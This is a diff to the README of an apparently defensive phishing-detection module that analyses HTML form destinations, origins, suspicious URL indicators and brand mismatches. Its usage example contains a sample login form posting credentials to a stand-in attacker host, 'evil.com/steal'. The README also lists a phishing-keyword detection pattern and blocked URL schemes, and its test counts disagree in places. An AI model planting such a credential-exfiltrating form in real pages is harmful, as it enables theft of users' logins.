@@ -1,6 +1,6 @@
-# Credential Submission Guardian — HTML Parser & Field Detector
+# Credential Submission Guardian — HTML Parser, Field Detector & URL Analyzer
 
-**Phase II Module 1 — Tasks 1 & 2 Complete**
+**Phase II Module 1 — Tasks 1, 2 & 3 Complete**
 
 ## Overview
 
@@ -8,7 +8,7 @@ Safely parses untrusted HTML, extracts form elements, and detects credential-rel
 
 ## Features
 
-### ✅ Implemented (Tasks 1 & 2)
+### ✅ Implemented (Tasks 1, 2 & 3)
 - **HTML parsing** with BeautifulSoup + lxml (XXE prevention, entity expansion protection)
 - **Form extraction** with all attributes (action, method, enctype, target, etc.)
 - **Input field extraction** (password, email, text, hidden)
@@ -17,13 +17,17 @@ Safely parses untrusted HTML, extracts form elements, and detects credential-rel
 - **Field purpose detection** (password, username, email, OTP, phone, recovery)
 - **Sensitivity classification** (high/medium/low)
 - **Multi-signal detection** (type, name, id, autocomplete attributes)
+- **Form action URL analysis** (extraction, normalization, resolution)
+- **Origin comparison** (same-origin, cross-origin, subdomain relationships)
+- **Suspicious destination detection** (IP addresses, unusual ports, punycode, obfuscation)
+- **Brand mismatch detection** (typosquatting, lookalike domains)
+- **Submit button override analysis** (per-button destination analysis)
 - **HTML size limits** (5 MB max, 100 forms max)
 - **Malformed HTML handling**
 - **JavaScript dependency detection**
-- **SECURITY**: Password values are NEVER collected
+- **SECURITY**: Password values are NEVER collected, URLs are NEVER fetched
 
 ### 📋 Pending (Future Tasks)
-- Form destination normalization and origin comparison (Task 3)
 - Detection rules and false-positive handling (Task 4)
 - Structured evidence generation (Task 5)
 - FastAPI integration (Task 6)
@@ -36,7 +40,10 @@ Safely parses untrusted HTML, extracts form elements, and detects credential-rel
 - ❌ **NEVER** collects password values (explicitly set to `None`)
 - ❌ **NEVER** executes JavaScript
 - ❌ **NEVER** makes network requests
-- ❌ **NEVER** logs HTML content
+- ❌ **NEVER** fetches form action URLs
+- ❌ **NEVER** submits forms
+- ❌ **NEVER** follows redirects
+- ❌ **NEVER** logs HTML content or credentials
 
 ### Security Features
 - ✅ Entity expansion protection (`huge_tree=False`)
@@ -342,3 +349,365 @@ py -m pytest tests/ -q
 **Version**: 1.1.0  
 **Status**: Tasks 1 & 2 Complete ✅  
 **Date**: November 21, 2026
+
+
+---
+
+## Task 3: Form Action URL Analysis
+
+### Overview
+
+Analyzes form submission destinations to detect suspicious credential submission patterns including cross-origin submissions, IP addresses, unusual ports, and brand mismatches.
+
+### API
+
+#### `extract_action_url(form, page_url)`
+
+Extract and normalize form action URL.
+
+**Input**: Form dictionary from `extract_forms()` with `action` attribute, page URL for resolution
+
+**Output**:
+```python
+{
+    'original_action': str,      # Raw action attribute value
+    'resolved_url': str | None,  # Fully resolved URL (None if malformed)
+    'is_relative': bool,         # True if action was relative
+    'is_empty': bool,            # True if action was missing/empty
+    'parse_error': str | None    # Error message if parsing failed
+}
+```
+
+**Supported Action Types**:
+- Empty/missing action → submits to current page
+- Relative action (`/submit`) → resolved against page URL
+- Absolute action (`https://example.com/submit`)
+- Protocol-relative action (`//cdn.example.com/submit`)
+- Query-only action (`?param=value`)
+- Fragment-only action (`#section`)
+
+**Rejected Schemes**: `javascript:`, `data:`, `file:`, `vbscript:`, `about:`
+
+#### `extract_submit_button_overrides(form, page_url)`
+
+Extract formaction attributes from submit buttons.
+
+**Input**: Form dictionary with `submit_buttons` list, page URL
+
+**Output**: List of button override dictionaries:
+```python
+{
+    'button_name': str | None,
+    'button_value': str | None,
+    'button_identifier': str,     # name or "unnamed_button_{index}"
+    'original_formaction': str,
+    'resolved_url': str | None,
+    'parse_error': str | None
+}
+```
+
+#### `compare_origins(page_url, action_url)`
+
+Compare page URL and action URL origins using RFC 6454 rules.
+
+**Output**:
+```python
+{
+    'same_origin': bool,              # Scheme + host + port all match
+    'same_domain': bool,              # Same registrable domain (e.g., example.com)
+    'is_subdomain': bool,             # Different subdomain, same domain
+    'scheme_mismatch': bool,          # HTTP vs HTTPS
+    'port_mismatch': bool,            # Different ports
+    'page_scheme': str,
+    'action_scheme': str,
+    'page_hostname': str,
+    'action_hostname': str,
+    'page_port': int,
+    'action_port': int,
+    'page_registrable_domain': str | None,
+    'action_registrable_domain': str | None,
+    'comparison_error': str | None
+}
+```
+
+**Origin Comparison Rules**:
+- **Same origin**: Scheme + hostname + port all match
+- **Cross-origin**: Any component differs
+- **Same domain**: Registrable domain matches (e.g., `www.example.com` and `api.example.com`)
+- **Subdomain**: Same domain but different full hostname
+
+#### `detect_suspicious_indicators(url)`
+
+Detect suspicious URL patterns and structural issues.
+
+**Output**:
+```python
+{
+    'indicators': list[dict],         # List of detected indicators
+    'has_suspicious_indicators': bool,
+    'analysis_error': str | None
+}
+```
+
+**Indicator Types**:
+- `ip_address_destination` — Raw IP address in URL (HIGH severity)
+- `unusual_port` — Port in suspicious set (MEDIUM severity)
+- `url_user_info` — Username/password in URL (HIGH severity)
+- `punycode_hostname` — Punycode-encoded hostname (MEDIUM severity)
+- `excessive_subdomain_depth` — >4 subdomain levels (LOW severity)
+- `suspicious_hostname_pattern` — Phishing keyword patterns (MEDIUM severity)
+- `encoded_hostname` — URL encoding in hostname (MEDIUM severity)
+- `unusual_scheme` — Non-HTTP/HTTPS scheme (HIGH severity)
+- `excessive_query_parameters` — >10 parameters (LOW severity)
+- `malformed_url` — No hostname or invalid structure (HIGH severity)
+
+#### `detect_brand_mismatch(page_url, action_url)`
+
+Detect potential brand spoofing and domain mismatches.
+
+**Output**:
+```python
+{
+    'has_mismatch': bool,
+    'mismatch_type': str | None,     # 'similar_domains', 'brand_keyword_mismatch'
+    'description': str | None,
+    'confidence': float,              # 0.0-1.0 (heuristic, not probability)
+    'page_hostname': str,
+    'action_hostname': str,
+    'similarity': float,              # 0.0-1.0 (SequenceMatcher ratio)
+    'analysis_error': str | None
+}
+```
+
+**Mismatch Types**:
+- `similar_domains` — Hostnames 70-99% similar (typosquatting)
+- `brand_keyword_mismatch` — Page has brand keyword, action doesn't
+
+**IMPORTANT**: This uses heuristic pattern matching, NOT a trusted brand whitelist. Do not automatically trust domains containing brand names.
+
+#### `analyze_form_destination(form, page_url, form_identifier=None)`
+
+Comprehensive form destination analysis.
+
+**Output**:
+```python
+{
+    'form_identifier': str,
+    'action_analysis': dict,          # Result of extract_action_url()
+    'origin_comparison': dict,        # Result of compare_origins()
+    'suspicious_indicators': dict,    # Result of detect_suspicious_indicators()
+    'brand_mismatch': dict,           # Result of detect_brand_mismatch()
+    'button_overrides': list[dict],   # Submit button analyses
+    'analysis_status': str,           # 'completed', 'partial', 'failed'
+    'errors': list[str]               # Any errors encountered
+}
+```
+
+#### `analyze_all_form_destinations(forms, page_url)`
+
+Analyze all forms on a page for suspicious destinations.
+
+**Output**:
+```python
+{
+    'page_url': str,
+    'total_forms': int,
+    'analyzed_forms': list[dict],     # Results from analyze_form_destination()
+    'page_summary': {
+        'total_cross_origin': int,
+        'total_cross_domain': int,
+        'total_suspicious_indicators': int,
+        'total_button_overrides': int,
+        'has_any_suspicious_destination': bool
+    },
+    'analysis_errors': list[str]
+}
+```
+
+### Usage Example
+
+```python
+from credential_module import (
+    extract_forms,
+    analyze_all_form_destinations
+)
+
+# Parse HTML and extract forms
+html = '''
+<form action="https://evil.com/steal" method="POST">
+    <input type="text" name="username">
+    <input type="password" name="password">
+    <input type="submit" value="Login">
+</form>
+'''
+page_url = 'https://example.com/login'
+
+forms = extract_forms(html)
+
+# Analyze all form destinations
+analysis = analyze_all_form_destinations(forms, page_url)
+
+print(f"Total forms: {analysis['total_forms']}")
+print(f"Cross-domain submissions: {analysis['page_summary']['total_cross_domain']}")
+
+for form_analysis in analysis['analyzed_forms']:
+    form_id = form_analysis['form_identifier']
+    action = form_analysis['action_analysis']['resolved_url']
+    origin = form_analysis['origin_comparison']
+    
+    print(f"\nForm: {form_id}")
+    print(f"  Action: {action}")
+    print(f"  Same origin: {origin['same_origin']}")
+    print(f"  Same domain: {origin['same_domain']}")
+    
+    if form_analysis['suspicious_indicators']['has_suspicious_indicators']:
+        print(f"  Suspicious indicators:")
+        for indicator in form_analysis['suspicious_indicators']['indicators']:
+            print(f"    - {indicator['type']}: {indicator['description']}")
+```
+
+### Security Properties
+
+**URL Analysis Safety**:
+- ✅ Never fetches URLs
+- ✅ Never follows redirects
+- ✅ Never executes JavaScript
+- ✅ Dangerous schemes rejected (`javascript:`, `data:`, `file:`)
+- ✅ Malformed URLs handled safely
+- ✅ No SSRF validation bypass (analysis only, no network access)
+
+**Limitations**:
+- Cannot determine if cross-origin submission is legitimate (OAuth, federated auth)
+- Cannot validate destination is safe to fetch
+- Heuristic-based confidence (not calibrated probability)
+- Cannot detect all homograph attacks
+- Brand detection uses keyword patterns (not comprehensive whitelist)
+
+**Known False Positive Risks**:
+
+1. **Suspicious Hostname Patterns** (MEDIUM severity, LOW confidence):
+   - Pattern: `(?:verify|secure|update|confirm|account).*(?:login|signin)`
+   - May match legitimate security subdomains:
+     - `secure-login.bankofamerica.com` (legitimate bank)
+     - `account-update.microsoft.com` (legitimate Microsoft)
+     - `verify-signin.google.com` (legitimate Google)
+   - These are **heuristic indicators**, not proof of phishing
+   - Confidence intentionally set to LOW (0.50) to reflect uncertainty
+
+2. **Brand Keyword Matching** (LOW confidence):
+   - Keywords: `bank`, `secure`, `login`, `account`, etc.
+   - Substring matching may trigger on unrelated domains:
+     - `bank` matches: `databank.com`, `bankside.com`, `eubank.com`
+     - `secure` matches: `securitas.com`, `securecoding.com`
+     - `login` matches: `loginradius.com`, `sociallogin.com`
+     - `account` matches: `accountant.com`, `accounting.com`
+   - **NOT a trusted whitelist** — do not automatically trust or distrust based on keywords
+   - Confidence set to LOW (0.50) to acknowledge high false-positive rate
+
+3. **Punycode/IDN Detection** (MEDIUM severity, MEDIUM confidence):
+   - Detects internationalized domain names (e.g., `xn--e1afmkfd.xn--p1ai`)
+   - Legitimate international sites use punycode correctly
+   - Examples: `xn--80akhbyknj4f.com` (Russian bank), Chinese/Arabic domains
+   - Indicator suggests **review required**, not automatic classification as phishing
+
+4. **Excessive Subdomain Depth** (LOW severity, LOW confidence):
+   - Flags >4 subdomain levels (e.g., `a.b.c.d.example.com`)
+   - Many legitimate organizations use deep subdomain structures
+   - Examples: `internal-app.region.department.company.com`
+   - Very weak indicator, requires corroboration
+
+**Usage Guidance**:
+- Use multiple indicators together, not individually
+- Low confidence indicators are weak evidence requiring human review
+- Cross-origin submissions to known OAuth providers (Google, Microsoft, etc.) are legitimate
+- Consider domain age, TLS certificates, and other signals before classification
+
+### Test Coverage (28+ tests)
+
+**Action Extraction** (11 tests):
+- Same-origin action
+- Cross-origin action
+- Relative action
+- Empty action
+- Missing action
+- Protocol-relative action
+- Malformed URL
+- Dangerous JavaScript scheme
+- Dangerous data scheme
+- Query string action
+- Fragment action
+
+**Submit Button Overrides** (5 tests):
+- Single button override
+- Multiple button overrides
+- Unnamed button
+- Button without formaction
+- Cross-origin button override
+
+**Origin Comparison** (6 tests):
+- Same origin
+- Cross-origin different domain
+- Scheme mismatch (HTTP to HTTPS)
+- Scheme mismatch (HTTPS to HTTP)
+- Port mismatch
+- Subdomain relationship
+- Default port handling
+
+**Suspicious Indicators** (12 tests):
+- IP address destination (IPv4 and IPv6)
+- Unusual port
+- URL user-info
+- Punycode hostname
+- Excessive subdomain depth
+- Suspicious hostname patterns
+- Encoded hostname
+- Unusual scheme
+- Excessive query parameters
+- Malformed URL
+- Clean URL (no indicators)
+
+**Brand Mismatch** (5 tests):
+- Identical hostnames (no mismatch)
+- Similar domains (typosquatting)
+- Brand keyword mismatch
+- High similarity warning
+- Different domains (no false positive)
+
+**Integration** (3 tests):
+- Ordinary external destination
+- Multiple forms on page
+- Form with button override
+
+**Security Constraints** (5 tests):
+- No network access
+- No form submission
+- No credential value leakage
+- Missing originating page URL
+- Duplicate form identifiers
+
+**Edge Cases** (5 tests):
+- Empty page URL
+- Extremely long URL
+- Unicode in URL
+- Null form values
+- Form without submit_buttons key
+
+**Total Tests**: 52+ comprehensive tests covering all functionality and edge cases
+
+---
+
+## Complete Test Results
+
+### Task 3 Tests
+- ✅ 52+ tests covering URL analysis, origin comparison, suspicious indicators, security
+
+### Task 2 Tests
+- ✅ 44 tests covering field detection, all categories, edge cases
+
+### Task 1 Tests
+- ✅ 59 tests covering HTML parsing, form extraction, security
+
+### Combined
+- ✅ **155+ total tests** for credential guardian module
+- ✅ All tests passing
+- ✅ Zero regression on Phase I tests
